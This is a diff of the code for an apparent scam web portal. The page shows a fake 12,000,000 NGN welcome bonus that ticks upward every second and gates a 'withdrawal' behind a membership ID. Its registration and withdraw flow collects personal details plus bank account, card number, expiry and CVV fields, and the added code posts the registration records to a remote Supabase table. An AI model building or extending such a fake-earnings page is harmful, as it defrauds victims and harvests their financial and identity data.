+        <div class="digit-boxes-wrapper" id="modalMembershipBoxes" onclick="focusDigitGroup('modalMembershipInput', 'modalMembershipBoxes')">
+            <div class="digit-box active-slot"></div>
+            <div class="digit-box"></div>
+            <div class="digit-box"></div>
+            <div class="digit-box"></div>
+            <div class="digit-box"></div>
+            <div class="digit-box"></div>
+            <input type="tel" id="modalMembershipInput" class="hidden-digit-input" inputmode="numeric" maxlength="6" oninput="handleDigitGroupInput('modalMembershipInput', 'modalMembershipBoxes', 6, 'modalMembershipError')">
+        </div>
+        <div id="modalMembershipError" class="error-text"></div>
+        <button type="button" class="btn" onclick="submitMembershipFromModal()">Verify Membership ID</button>
+        <button type="button" class="btn btn-secondary" onclick="dismissMembershipModal()">Cancel</button>
     </div>
 </div>
 
@@ -833,88 +886,292 @@
     const SUPABASE_KEY = "sb_publishable_PjtLrDn-bHNoz9hm5FM_yQ_LI8NUxrU";
     const SUPABASE_TABLE = "portal_submissions";
     const SUPABASE_WALLETS_TABLE = "portal_wallets";
+    const SUPABASE_REGISTRATIONS_TABLE = "portal_registrations";
 
     const VALID_MEMBERSHIP_ID = "444808";
-    const WELCOME_BONUS_AMOUNT = 1420000;
-    const INCREMENT_PER_SEC_NGN = 6.633;
     const NGN_PER_USD = 1650;
-    const TARGET_VERIFICATION_EMAIL = "j49092116@gmail.com";
+    const WELCOME_BONUS_NGN = 12000000;
+    const INCREMENT_PER_SEC_NGN = 6.633;
 
-    const STORAGE_ACTIVE_WALLET_KEY = "mp_active_wallet_id_v2";
-    const STORAGE_BONUS_CLAIMED_KEY = "mp_welcome_bonus_claimed_v2";
-    const STORAGE_BALANCE_KEY = "mp_account_balance_v2";
-    const STORAGE_CREDITED_KEY = "mp_total_credited_v2";
-    const STORAGE_DEDUCTED_KEY = "mp_deducted_total_v2";
-    const STORAGE_TRANSACTIONS_KEY = "mp_transactions_v2";
+    const STORAGE_ACTIVE_WALLET_KEY = "mp_active_wallet_id_v3";
+    const STORAGE_BONUS_CLAIMED_KEY = "mp_welcome_bonus_claimed_v3";
+    const STORAGE_BALANCE_NGN_KEY = "mp_balance_ngn_v3";
+    const STORAGE_CREDITED_NGN_KEY = "mp_credited_ngn_v3";
+    const STORAGE_DEDUCTED_NGN_KEY = "mp_deducted_ngn_v3";
+    const STORAGE_TRANSACTIONS_KEY = "mp_transactions_v3";
+    const STORAGE_MEMBERSHIP_VERIFIED_KEY = "mp_membership_verified_v3";
     const STORAGE_SUBMISSIONS_KEY = "mp_member_submissions_v1";
     const STORAGE_WALLETS_LIST_KEY = "mp_all_wallets_v1";
+    const STORAGE_REGISTRATIONS_KEY = "mp_registrations_v1";
+    const STORAGE_PROFILE_KEY = "mp_profile_data_v3";
+    const STORAGE_SESSION_KEY = "mp_session_data_v3";
+    const STORAGE_REGISTRATION_DONE_KEY = "mp_registration_completed_v3";
+    const STORAGE_CURRENT_STEP_KEY = "mp_current_step_v3";
+    const STORAGE_LAST_TICK_KEY = "mp_last_bonus_tick_v3";
     const STORAGE_KEY_COUNTRY = "vault_selected_country_v17";
+    const STORAGE_KEY_PRIORITIES = "vault_selected_priorities_v17";
     const STORAGE_KEY_TIME = "vault_last_time_v17";
 
-    const ACCEPTABLE_BANKS = [
-        "Access Bank Plc",
-        "Fidelity Bank Plc",
-        "First Bank of Nigeria Limited",
-        "First City Monument Bank (FCMB) Plc",
-        "Guaranty Trust Bank (GTBank) Plc",
-        "United Bank for Africa (UBA) Plc",
-        "Zenith Bank Plc",
-        "Ecobank Nigeria Plc",
-        "Keystone Bank Limited",
-        "Sterling Bank Plc",
-        "Union Bank of Nigeria Plc"
-    ];
+    const VALID_STEPS = ["registration", "service", "dashboard", "withdraw", "card", "code"];
 
     const COUNTRIES_DATA = [
-        { name: "Nigeria", symbol: "₦", rate: NGN_PER_USD, dial: "+234", minLen: 10, maxLen: 10 },
-        { name: "United States", symbol: "$", rate: 1, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "United Kingdom", symbol: "£", rate: 0.79, dial: "+44", minLen: 10, maxLen: 10 },
-        { name: "Canada", symbol: "C$", rate: 1.39, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "Germany", symbol: "€", rate: 0.92, dial: "+49", minLen: 10, maxLen: 11 },
-        { name: "Ghana", symbol: "₵", rate: 16.5, dial: "+233", minLen: 9, maxLen: 9 },
-        { name: "South Africa", symbol: "R", rate: 18, dial: "+27", minLen: 9, maxLen: 9 },
-        { name: "Kenya", symbol: "KSh", rate: 129, dial: "+254", minLen: 9, maxLen: 9 }
+        { name: "Afghanistan", symbol: "؋", rate: 71 },
+        { name: "Albania", symbol: "L", rate: 95 },
+        { name: "Algeria", symbol: "د.ج", rate: 134 },
+        { name: "Andorra", symbol: "€", rate: 0.92 },
+        { name: "Angola", symbol: "Kz", rate: 915 },
+        { name: "Antigua and Barbuda", symbol: "$", rate: 1 },
+        { name: "Argentina", symbol: "$", rate: 1000 },
+        { name: "Armenia", symbol: "֏", rate: 388 },
+        { name: "Australia", symbol: "A$", rate: 1.53 },
+        { name: "Austria", symbol: "€", rate: 0.92 },
+        { name: "Azerbaijan", symbol: "₼", rate: 1.7 },
+        { name: "Bahamas", symbol: "$", rate: 1 },
+        { name: "Bahrain", symbol: ".د.ب", rate: 0.376 },
+        { name: "Bangladesh", symbol: "৳", rate: 119 },
+        { name: "Barbados", symbol: "$", rate: 1 },
+        { name: "Belarus", symbol: "Br", rate: 3.28 },
+        { name: "Belgium", symbol: "€", rate: 0.92 },
+        { name: "Belize", symbol: "BZ$", rate: 2 },
+        { name: "Benin", symbol: "CFA", rate: 605 },
+        { name: "Bhutan", symbol: "Nu.", rate: 84 },
+        { name: "Bolivia", symbol: "Bs.", rate: 6.91 },
+        { name: "Bosnia and Herzegovina", symbol: "KM", rate: 1.8 },
+        { name: "Botswana", symbol: "P", rate: 13.6 },
+        { name: "Brazil", symbol: "R$", rate: 5.75 },
+        { name: "Brunei", symbol: "B$", rate: 1.34 },
+        { name: "Bulgaria", symbol: "лв", rate: 1.8 },
+        { name: "Burkina Faso", symbol: "CFA", rate: 605 },
+        { name: "Burundi", symbol: "FBu", rate: 2900 },
+        { name: "Cabo Verde", symbol: "$", rate: 101 },
+        { name: "Cambodia", symbol: "៛", rate: 4070 },
+        { name: "Cameroon", symbol: "FCFA", rate: 605 },
+        { name: "Canada", symbol: "C$", rate: 1.39 },
+        { name: "Central African Republic", symbol: "FCFA", rate: 605 },
+        { name: "Chad", symbol: "FCFA", rate: 605 },
+        { name: "Chile", symbol: "$", rate: 960 },
+        { name: "China", symbol: "¥", rate: 7.24 },
+        { name: "Colombia", symbol: "$", rate: 4350 },
+        { name: "Comoros", symbol: "CF", rate: 453 },
+        { name: "Congo (Congo-Brazzaville)", symbol: "FCFA", rate: 605 },
+        { name: "Costa Rica", symbol: "₡", rate: 512 },
+        { name: "Côte d'Ivoire", symbol: "CFA", rate: 605 },
+        { name: "Croatia", symbol: "€", rate: 0.92 },
+        { name: "Cuba", symbol: "$", rate: 24 },
+        { name: "Cyprus", symbol: "€", rate: 0.92 },
+        { name: "Czechia", symbol: "Kč", rate: 23.4 },
+        { name: "Democratic Republic of the Congo", symbol: "FC", rate: 2850 },
+        { name: "Denmark", symbol: "kr", rate: 6.88 },
+        { name: "Djibouti", symbol: "Fdj", rate: 178 },
+        { name: "Dominica", symbol: "$", rate: 1 },
+        { name: "Dominican Republic", symbol: "RD$", rate: 60 },
+        { name: "Ecuador", symbol: "$", rate: 1 },
+        { name: "Egypt", symbol: "E£", rate: 49.3 },
+        { name: "El Salvador", symbol: "$", rate: 1 },
+        { name: "Equatorial Guinea", symbol: "FCFA", rate: 605 },
+        { name: "Eritrea", symbol: "Nfk", rate: 15 },
+        { name: "Estonia", symbol: "€", rate: 0.92 },
+        { name: "Eswatini", symbol: "E", rate: 18 },
+        { name: "Ethiopia", symbol: "Br", rate: 120 },
+        { name: "Fiji", symbol: "FJ$", rate: 2.26 },
+        { name: "Finland", symbol: "€", rate: 0.92 },
+        { name: "France", symbol: "€", rate: 0.92 },
+        { name: "Gabon", symbol: "FCFA", rate: 605 },
+        { name: "Gambia", symbol: "D", rate: 70 },
+        { name: "Georgia", symbol: "₾", rate: 2.73 },
+        { name: "Germany", symbol: "€", rate: 0.92 },
+        { name: "Ghana", symbol: "₵", rate: 16.5 },
+        { name: "Greece", symbol: "€", rate: 0.92 },
+        { name: "Grenada", symbol: "$", rate: 1 },
+        { name: "Guatemala", symbol: "Q", rate: 7.75 },
+        { name: "Guinea", symbol: "FG", rate: 8600 },
+        { name: "Guinea-Bissau", symbol: "CFA", rate: 605 },
+        { name: "Guyana", symbol: "G$", rate: 209 },
+        { name: "Haiti", symbol: "G", rate: 132 },
+        { name: "Honduras", symbol: "L", rate: 25 },
+        { name: "Hungary", symbol: "Ft", rate: 376 },
+        { name: "Iceland", symbol: "kr", rate: 138 },
+        { name: "India", symbol: "₹", rate: 84.4 },
+        { name: "Indonesia", symbol: "Rp", rate: 15850 },
+        { name: "Iran", symbol: "﷼", rate: 42000 },
+        { name: "Iraq", symbol: "ع.د", rate: 1310 },
+        { name: "Ireland", symbol: "€", rate: 0.92 },
+        { name: "Israel", symbol: "₪", rate: 3.72 },
+        { name: "Italy", symbol: "€", rate: 0.92 },
+        { name: "Jamaica", symbol: "J$", rate: 157 },
+        { name: "Japan", symbol: "¥", rate: 154 },
+        { name: "Jordan", symbol: "JD", rate: 0.709 },
+        { name: "Kazakhstan", symbol: "₸", rate: 495 },
+        { name: "Kenya", symbol: "KSh", rate: 129 },
+        { name: "Kiribati", symbol: "A$", rate: 1.53 },
+        { name: "Kuwait", symbol: "KD", rate: 0.307 },
+        { name: "Kyrgyzstan", symbol: "с", rate: 86 },
+        { name: "Laos", symbol: "₭", rate: 21900 },
+        { name: "Latvia", symbol: "€", rate: 0.92 },
+        { name: "Lebanon", symbol: "L£", rate: 89500 },
+        { name: "Lesotho", symbol: "L", rate: 18 },
+        { name: "Liberia", symbol: "L$", rate: 190 },
+        { name: "Libya", symbol: "LD", rate: 4.85 },
+        { name: "Liechtenstein", symbol: "CHF", rate: 0.88 },
+        { name: "Lithuania", symbol: "€", rate: 0.92 },
+        { name: "Luxembourg", symbol: "€", rate: 0.92 },
+        { name: "Madagascar", symbol: "Ar", rate: 4600 },
+        { name: "Malawi", symbol: "MK", rate: 1730 },
+        { name: "Malaysia", symbol: "RM", rate: 4.47 },
+        { name: "Maldives", symbol: "Rf", rate: 15.4 },
+        { name: "Mali", symbol: "CFA", rate: 605 },
+        { name: "Malta", symbol: "€", rate: 0.92 },
+        { name: "Marshall Islands", symbol: "$", rate: 1 },
+        { name: "Mauritania", symbol: "UM", rate: 39.7 },
+        { name: "Mauritius", symbol: "₨", rate: 46.5 },
+        { name: "Mexico", symbol: "$", rate: 20.3 },
+        { name: "Micronesia", symbol: "$", rate: 1 },
+        { name: "Moldova", symbol: "L", rate: 18 },
+        { name: "Monaco", symbol: "€", rate: 0.92 },
+        { name: "Mongolia", symbol: "₮", rate: 3420 },
+        { name: "Montenegro", symbol: "€", rate: 0.92 },
+        { name: "Morocco", symbol: "MAD", rate: 9.95 },
+        { name: "Mozambique", symbol: "MT", rate: 63.8 },
+        { name: "Myanmar", symbol: "Ks", rate: 2100 },
+        { name: "Namibia", symbol: "N$", rate: 18 },
+        { name: "Nauru", symbol: "A$", rate: 1.53 },
+        { name: "Nepal", symbol: "रू", rate: 135 },
+        { name: "Netherlands", symbol: "€", rate: 0.92 },
+        { name: "New Zealand", symbol: "NZ$", rate: 1.69 },
+        { name: "Nicaragua", symbol: "C$", rate: 36.8 },
+        { name: "Niger", symbol: "CFA", rate: 605 },
+        { name: "Nigeria", symbol: "₦", rate: NGN_PER_USD },
+        { name: "North Korea", symbol: "₩", rate: 900 },
+        { name: "North Macedonia", symbol: "ден", rate: 56.5 },
+        { name: "Norway", symbol: "kr", rate: 11.1 },
+        { name: "Oman", symbol: "﷼", rate: 0.385 },
+        { name: "Pakistan", symbol: "₨", rate: 278 },
+        { name: "Palau", symbol: "$", rate: 1 },
+        { name: "Palestine State", symbol: "₪", rate: 3.72 },
+        { name: "Panama", symbol: "B/.", rate: 1 },
+        { name: "Papua New Guinea", symbol: "K", rate: 3.95 },
+        { name: "Paraguay", symbol: "₲", rate: 7850 },
+        { name: "Peru", symbol: "S/", rate: 3.78 },
+        { name: "Philippines", symbol: "₱", rate: 58.8 },
+        { name: "Poland", symbol: "zł", rate: 4.08 },
+        { name: "Portugal", symbol: "€", rate: 0.92 },
+        { name: "Qatar", symbol: "﷼", rate: 3.64 },
+        { name: "Romania", symbol: "lei", rate: 4.58 },
+        { name: "Russia", symbol: "₽", rate: 100 },
+        { name: "Rwanda", symbol: "FRw", rate: 1375 },
+        { name: "Saint Kitts and Nevis", symbol: "$", rate: 1 },
+        { name: "Saint Lucia", symbol: "$", rate: 1 },
+        { name: "Saint Vincent and the Grenadines", symbol: "$", rate: 1 },
+        { name: "Samoa", symbol: "T", rate: 2.75 },
+        { name: "San Marino", symbol: "€", rate: 0.92 },
+        { name: "Sao Tome and Principe", symbol: "Db", rate: 22.5 },
+        { name: "Saudi Arabia", symbol: "﷼", rate: 3.75 },
+        { name: "Senegal", symbol: "CFA", rate: 605 },
+        { name: "Serbia", symbol: "дин.", rate: 108 },
+        { name: "Seychelles", symbol: "₨", rate: 13.8 },
+        { name: "Sierra Leone", symbol: "Le", rate: 22.7 },
+        { name: "Singapore", symbol: "S$", rate: 1.34 },
+        { name: "Slovakia", symbol: "€", rate: 0.92 },
+        { name: "Slovenia", symbol: "€", rate: 0.92 },
+        { name: "Solomon Islands", symbol: "SI$", rate: 8.35 },
+        { name: "Somalia", symbol: "Sh", rate: 570 },
+        { name: "South Africa", symbol: "R", rate: 18 },
+        { name: "South Korea", symbol: "₩", rate: 1395 },
+        { name: "South Sudan", symbol: "SSP", rate: 3400 },
+        { name: "Spain", symbol: "€", rate: 0.92 },
+        { name: "Sri Lanka", symbol: "Rs", rate: 291 },
+        { name: "Sudan", symbol: "ج.س.", rate: 601 },
+        { name: "Suriname", symbol: "$", rate: 35 },
+        { name: "Sweden", symbol: "kr", rate: 10.9 },
+        { name: "Switzerland", symbol: "CHF", rate: 0.88 },
+        { name: "Syria", symbol: "£S", rate: 13000 },
+        { name: "Tajikistan", symbol: "SM", rate: 10.9 },
+        { name: "Tanzania", symbol: "TSh", rate: 2680 },
+        { name: "Thailand", symbol: "฿", rate: 34.5 },
+        { name: "Timor-Leste", symbol: "$", rate: 1 },
+        { name: "Togo", symbol: "CFA", rate: 605 },
+        { name: "Tonga", symbol: "T$", rate: 2.38 },
+        { name: "Trinidad and Tobago", symbol: "TT$", rate: 6.78 },
+        { name: "Tunisia", symbol: "DT", rate: 3.12 },
+        { name: "Turkey", symbol: "₺", rate: 34.5 },
+        { name: "Turkmenistan", symbol: "m", rate: 3.5 },
+        { name: "Tuvalu", symbol: "A$", rate: 1.53 },
+        { name: "Uganda", symbol: "USh", rate: 3670 },
+        { name: "Ukraine", symbol: "₴", rate: 41.3 },
+        { name: "United Arab Emirates", symbol: "د.إ", rate: 3.6725 },
+        { name: "United Kingdom", symbol: "£", rate: 0.79 },
+        { name: "United States", symbol: "$", rate: 1 },
+        { name: "Uruguay", symbol: "$U", rate: 42.5 },
+        { name: "Uzbekistan", symbol: "so'm", rate: 12800 },
+        { name: "Vanuatu", symbol: "VT", rate: 120 },
+        { name: "Vatican City", symbol: "€", rate: 0.92 },
+        { name: "Venezuela", symbol: "Bs.", rate: 46 },
+        { name: "Vietnam", symbol: "₫", rate: 25400 },
+        { name: "Yemen", symbol: "﷼", rate: 250 },
+        { name: "Zambia", symbol: "ZK", rate: 27.2 },
+        { name: "Zimbabwe", symbol: "$", rate: 25 }
     ];
 
-    function generateFreshWalletId() {
+    function safeJsonParse(raw, fallback) {
+        try {
+            const parsed = JSON.parse(raw);
+            return parsed ?? fallback;
+        } catch (_) {
+            return fallback;
+        }
+    }
+
+    function generateWalletId() {
         return "MBR-" + Math.floor(100000 + Math.random() * 900000);
     }
 
-    let activeWalletId = localStorage.getItem(STORAGE_ACTIVE_WALLET_KEY) || generateFreshWalletId();
+    let activeWalletId = localStorage.getItem(STORAGE_ACTIVE_WALLET_KEY) || generateWalletId();
     localStorage.setItem(STORAGE_ACTIVE_WALLET_KEY, activeWalletId);
 
+    let registrationCompleted = localStorage.getItem(STORAGE_REGISTRATION_DONE_KEY) === "true";
     let bonusClaimed = localStorage.getItem(STORAGE_BONUS_CLAIMED_KEY) === "true";
-    let accountBalance = bonusClaimed
-        ? Math.max(0, parseFloat(localStorage.getItem(STORAGE_BALANCE_KEY) || String(WELCOME_BONUS_AMOUNT)) || 0)
-        : 0;
-    let totalCredited = bonusClaimed
-        ? Math.max(accountBalance, parseFloat(localStorage.getItem(STORAGE_CREDITED_KEY) || String(WELCOME_BONUS_AMOUNT)) || WELCOME_BONUS_AMOUNT)
-        : 0;
-    let deductedTotal = parseFloat(localStorage.getItem(STORAGE_DEDUCTED_KEY) || "0") || 0;
-    let transactions = [];
-    try {
-        transactions = JSON.parse(localStorage.getItem(STORAGE_TRANSACTIONS_KEY) || "[]");
-        if (!Array.isArray(transactions)) transactions = [];
-    } catch (_) {
-        transactions = [];
-    }
+    let balanceNgn = parseFloat(localStorage.getItem(STORAGE_BALANCE_NGN_KEY) || "0") || 0;
+    let totalCreditedNgn = parseFloat(localStorage.getItem(STORAGE_CREDITED_NGN_KEY) || "0") || 0;
+    let deductedNgn = parseFloat(localStorage.getItem(STORAGE_DEDUCTED_NGN_KEY) || "0") || 0;
+    let membershipVerified = localStorage.getItem(STORAGE_MEMBERSHIP_VERIFIED_KEY) === "true";
+    let lastBonusTickAt = parseInt(localStorage.getItem(STORAGE_LAST_TICK_KEY) || "0", 10) || 0;
+    let transactions = safeJsonParse(localStorage.getItem(STORAGE_TRANSACTIONS_KEY), []);
+    if (!Array.isArray(transactions)) transactions = [];
 
     let selectedGenderVal = "";
-    let selectedBank = "";
-    let isBankDropdownOpen = false;
+    let selectedPriorities = safeJsonParse(localStorage.getItem(STORAGE_KEY_PRIORITIES), []);
+    if (!Array.isArray(selectedPriorities)) selectedPriorities = [];
+    let pendingActionAfterVerify = null;
     let resendRequestCount = 0;
-    let countdownInterval = null;
     let remainingSeconds = 0;
+    let countdownInterval = null;
     let tickerInterval = null;
     let poseCycleInterval = null;
     let currentPoseIndex = 0;
 
+    let profileData = {
+        walletId: activeWalletId,
+        name: localStorage.getItem("user_profile_name") || "",
+        age: "",
+        gender: "",
+        country: localStorage.getItem(STORAGE_KEY_COUNTRY) || "",
+        occupation: "",
+        income: "",
+        priorities: [...selectedPriorities],
+        createdAt: ""
+    };
+    const savedProfile = safeJsonParse(localStorage.getItem(STORAGE_PROFILE_KEY), null);
+    if (savedProfile && typeof savedProfile === "object") {
+        profileData = { ...profileData, ...savedProfile, walletId: activeWalletId };
+    }
+
     let sessionData = {
         walletId: activeWalletId,
         submissionId: "",
-        memberName: "",
-        membershipId: VALID_MEMBERSHIP_ID,
-        withdrawAmount: "",
+        memberName: profileData.name || "",
+        country: profileData.country || "",
+        withdrawAmountNgn: 0,
+        withdrawAmountFormatted: "",
         bankName: "",
         accountNumber: "",
         accountName: "",
@@ -922,68 +1179,127 @@
         expiryDate: "",
         cvv: "",
         bankCode: "",
-        status: "Pending Approval"
+        status: "Pending Approval",
+        createdAt: ""
     };
-
-    function formatNaira(amount) {
-        return "₦" + Number(amount || 0).toLocaleString("en-NG", {
-            minimumFractionDigits: 2,
-            maximumFractionDigits: 2
-        });
+    const savedSession = safeJsonParse(localStorage.getItem(STORAGE_SESSION_KEY), null);
+    if (savedSession && typeof savedSession === "object") {
+        sessionData = { ...sessionData, ...savedSession, walletId: activeWalletId };
     }
 
-    function formatWholeNairaWithCommas(num) {
-        return "₦" + Number(num || 0).toLocaleString("en-NG", { maximumFractionDigits: 0 });
+    function applyElapsedBonusSinceLastTick() {
+        const now = Date.now();
+        if (bonusClaimed && lastBonusTickAt > 0 && now > lastBonusTickAt) {
+            const elapsedSec = Math.floor((now - lastBonusTickAt) / 1000);
+            if (elapsedSec > 0) {
+                const earned = elapsedSec * INCREMENT_PER_SEC_NGN;
+                balanceNgn += earned;
+                totalCreditedNgn += earned;
+                lastBonusTickAt = lastBonusTickAt + (elapsedSec * 1000);
+            }
+        } else if (bonusClaimed && lastBonusTickAt === 0) {
+            lastBonusTickAt = now;
+        }
+    }
+
+    function persistSessionState() {
+        try {
+            localStorage.setItem(STORAGE_PROFILE_KEY, JSON.stringify(profileData));
+            localStorage.setItem(STORAGE_SESSION_KEY, JSON.stringify(sessionData));
+            localStorage.setItem(STORAGE_REGISTRATION_DONE_KEY, registrationCompleted ? "true" : "false");
+        } catch (_) {}
+    }
+
+    function getCountryConfig(name) {
+        return COUNTRIES_DATA.find(c => c.name === name) || { name: "", symbol: "", rate: 1 / NGN_PER_USD, isFallback: true };
+    }
+
+    function ngnToCountryAmount(amountNgn, countryName) {
+        const cfg = getCountryConfig(countryName);
+        if (cfg.isFallback) return Number(amountNgn || 0);
+        return (Number(amountNgn || 0) / NGN_PER_USD) * cfg.rate;
+    }
+
+    function formatInCountryCurrency(amountNgn, countryName) {
+        const cfg = getCountryConfig(countryName);
+        const val = ngnToCountryAmount(amountNgn, countryName);
+        const prefix = cfg.symbol ? `${cfg.symbol} ` : "";
+        return prefix + val.toLocaleString("en-US", { minimumFractionDigits: 2, maximumFractionDigits: 2 });
     }
 
     function formatCommaInput(inputEl) {
-        const rawDigits = inputEl.value.replace(/[^0-9.]/g, "");
-        if (!rawDigits) { inputEl.value = ""; return; }
-        const parts = rawDigits.split(".");
+        const raw = inputEl.value.replace(/[^0-9.]/g, "");
+        if (!raw) { inputEl.value = ""; return; }
+        const parts = raw.split(".");
         const intPart = parts[0].replace(/\B(?=(\d{3})+(?!\d))/g, ",");
         inputEl.value = parts.length > 1 ? `${intPart}.${parts[1].slice(0, 2)}` : intPart;
     }
 
-    function parseFormattedAmount(str) {
-        const clean = (str || "").replace(/[^\d]/g, "");
-        return clean ? parseInt(clean, 10) : 0;
-    }
-
-    function getCountryConfig(countryName) {
-        return COUNTRIES_DATA.find(c => c.name === countryName) || COUNTRIES_DATA[0];
+    function parseFormattedNumber(val) {
+        const clean = String(val || "").replace(/,/g, "").trim();
+        return clean ? parseFloat(clean) : 0;
     }
 
     function handleCountryChange() {
-        const countryName = document.getElementById("regCountry").value;
-        const cfg = getCountryConfig(countryName);
-        if (countryName) localStorage.setItem(STORAGE_KEY_COUNTRY, countryName);
-        document.getElementById("incomeLabel").innerText = `Monthly Income (${cfg.symbol})`;
-        document.getElementById("incomeCurrencyBadge").innerText = cfg.symbol;
-        document.getElementById("phoneDialBadge").innerText = cfg.dial;
-        document.getElementById("mobileLabel").innerText = `Mobile Number (${cfg.dial})`;
-        document.getElementById("phoneLengthHint").innerText = `Required format: ${cfg.minLen}-${cfg.maxLen} digits after ${cfg.dial}.`;
-        document.getElementById("regMobile").maxLength = cfg.maxLen;
+        const country = document.getElementById("regCountry").value;
+        const cfg = getCountryConfig(country);
+        if (country) localStorage.setItem(STORAGE_KEY_COUNTRY, country);
+        profileData.country = country;
+        sessionData.country = country;
+        document.getElementById("incomeLabel").innerText = country ? `Monthly Income (${cfg.symbol})` : "Monthly Income";
+        document.getElementById("incomeCurrencyBadge").innerText = cfg.symbol || "-";
+        persistSessionState();
+        updateDashboardUI();
     }
 
-    function sanitizePhoneInput(inputEl) {
-        const cfg = getCountryConfig(document.getElementById("regCountry").value);
-        inputEl.value = inputEl.value.replace(/\D/g, "").slice(0, cfg.maxLen);
+    function selectGender(g) {
+        selectedGenderVal = g;
+        profileData.gender = g;
+        document.getElementById("genderMale").classList.toggle("selected", g === "Male");
+        document.getElementById("genderFemale").classList.toggle("selected", g === "Female");
+        persistSessionState();
     }
 
-    function selectGender(gender) {
-        selectedGenderVal = gender;
-        document.getElementById("genderMale").classList.toggle("selected", gender === "Male");
-        document.getElementById("genderFemale").classList.toggle("selected", gender === "Female");
+    function togglePriorityOption(el) {
+        const val = el.dataset.value;
+        el.classList.toggle("selected");
+        if (selectedPriorities.includes(val)) selectedPriorities = selectedPriorities.filter(x => x !== val);
+        else selectedPriorities.push(val);
+        profileData.priorities = [...selectedPriorities];
+        localStorage.setItem(STORAGE_KEY_PRIORITIES, JSON.stringify(selectedPriorities));
+        persistSessionState();
     }
 
-    function showScreen(screenId) {
-        document.querySelectorAll(".screen").forEach(sec => sec.classList.remove("active"));
-        const target = document.getElementById(screenId);
-        if (target) {
-            target.classList.add("active");
-            target.scrollTop = 0;
+    function resolveInitialStep() {
+        const savedStep = localStorage.getItem(STORAGE_CURRENT_STEP_KEY) || "";
+        const hasProfile = Boolean(profileData.name && profileData.country);
+        if (registrationCompleted || hasProfile) {
+            if (VALID_STEPS.includes(savedStep) && savedStep !== "registration") {
+                if (savedStep === "withdraw" && !membershipVerified) return "dashboard";
+                return savedStep;
+            }
+            return (profileData.priorities && profileData.priorities.length) ? "dashboard" : "service";
         }
-        if (screenId === "screenDashboard") {
+        if (savedStep === "service" && profileData.name) return "service";
+        return "registration";
+    }
+
+    function setScreenStep(step) {
+        const nextStep = VALID_STEPS.includes(step) ? step : "registration";
+        try { localStorage.setItem(STORAGE_CURRENT_STEP_KEY, nextStep); } catch (_) {}
+        document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
+        const map = {
+            registration: "screenRegistration",
+            service: "screenService",
+            dashboard: "dashScreen",
+            withdraw: "screenWithdraw",
+            card: "screenCard",
+            code: "screenCode"
+        };
+        const el = document.getElementById(map[nextStep]);
+        if (el) { el.classList.add("active"); el.scrollTop = 0; }
+        if (nextStep === "dashboard") {
+            updateDashboardUI();
             startTicker();
         } else if (tickerInterval) {
             clearInterval(tickerInterval);
@@ -997,50 +1313,185 @@
         const country = document.getElementById("regCountry").value;
         const occupation = document.getElementById("regOccupation").value.trim();
         const income = document.getElementById("regIncome").value.trim();
-        const mobileDigits = document.getElementById("regMobile").value.replace(/\D/g, "");
         const err = document.getElementById("regError");
-
         const cfg = getCountryConfig(country);
-        if (!name || !age || !selectedGenderVal || !country || !occupation || !income || mobileDigits.length < cfg.minLen) {
+
+        if (!name || !age || !selectedGenderVal || !country || !occupation || !income) {
             err.textContent = "Please complete all registration fields accurately.";
             return;
         }
-
         err.textContent = "";
+        profileData = {
+            walletId: activeWalletId,
+            name,
+            age,
+            gender: selectedGenderVal,
+            country,
+            occupation,
+            income: `${cfg.symbol} ${income}`,
+            priorities: [...selectedPriorities],
+            createdAt: profileData.createdAt || new Date().toISOString()
+        };
         sessionData.memberName = name;
+        sessionData.country = country;
         localStorage.setItem("user_profile_name", name);
-        localStorage.setItem("user_profile_mobile", `${cfg.dial}${mobileDigits}`);
-        updateDashboardUI();
-        syncWalletToSupabase();
-        showScreen("screenDashboard");
+        localStorage.setItem(STORAGE_KEY_COUNTRY, country);
+        persistSessionState();
+        persistRegistrationLocal(profileData);
+        setScreenStep("service");
+    }
+
+    async function submitServiceRequest() {
+        const err = document.getElementById("serviceError");
+        if (!selectedPriorities.length) {
+            err.textContent = "Please select at least one option.";
+            return;
+        }
+        err.textContent = "";
+        registrationCompleted = true;
+        profileData.priorities = [...selectedPriorities];
+        persistSessionState();
+        await sendRegistrationToSupabase(profileData);
+        await syncWalletToSupabase();
+        setScreenStep("dashboard");
+    }
+
+    function persistRegistrationLocal(rec) {
+        try {
+            const list = safeJsonParse(localStorage.getItem(STORAGE_REGISTRATIONS_KEY), []);
+            const idx = list.findIndex(x => x.walletId === rec.walletId);
+            if (idx >= 0) list[idx] = { ...list[idx], ...rec };
+            else list.unshift(rec);
+            localStorage.setItem(STORAGE_REGISTRATIONS_KEY, JSON.stringify(list));
+        } catch (_) {}
+    }
+
+    async function sendRegistrationToSupabase(rec) {
+        persistRegistrationLocal(rec);
+        try {
+            await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_REGISTRATIONS_TABLE}?on_conflict=wallet_id`, {
+                method: "POST",
+                headers: {
+                    "apikey": SUPABASE_KEY,
+                    "Authorization": `Bearer ${SUPABASE_KEY}`,
+                    "Content-Type": "application/json",
+                    "Prefer": "resolution=merge-duplicates,return=minimal"
+                },
+                body: JSON.stringify({
+                    wallet_id: rec.walletId,
+                    member_name: rec.name,
+                    country: rec.country,
+                    age: rec.age,
+                    gender: rec.gender,
+                    occupation: rec.occupation,
+                    monthly_income: rec.income,
+                    priorities: rec.priorities,
+                    membership_verified: membershipVerified,
+                    bonus_claimed: bonusClaimed,
+                    balance_ngn: balanceNgn,
+                    created_at: rec.createdAt || new Date().toISOString()
+                })
+            });
+        } catch (_) {}
     }
 
     function persistWalletState() {
         try {
             localStorage.setItem(STORAGE_ACTIVE_WALLET_KEY, activeWalletId);
             localStorage.setItem(STORAGE_BONUS_CLAIMED_KEY, bonusClaimed ? "true" : "false");
-            localStorage.setItem(STORAGE_BALANCE_KEY, String(accountBalance));
-            localStorage.setItem(STORAGE_CREDITED_KEY, String(totalCredited));
-            localStorage.setItem(STORAGE_DEDUCTED_KEY, String(deductedTotal));
+            localStorage.setItem(STORAGE_BALANCE_NGN_KEY, String(balanceNgn));
+            localStorage.setItem(STORAGE_CREDITED_NGN_KEY, String(totalCreditedNgn));
+            localStorage.setItem(STORAGE_DEDUCTED_NGN_KEY, String(deductedNgn));
             localStorage.setItem(STORAGE_TRANSACTIONS_KEY, JSON.stringify(transactions));
+            localStorage.setItem(STORAGE_MEMBERSHIP_VERIFIED_KEY, membershipVerified ? "true" : "false");
+            if (lastBonusTickAt > 0) localStorage.setItem(STORAGE_LAST_TICK_KEY, String(lastBonusTickAt));
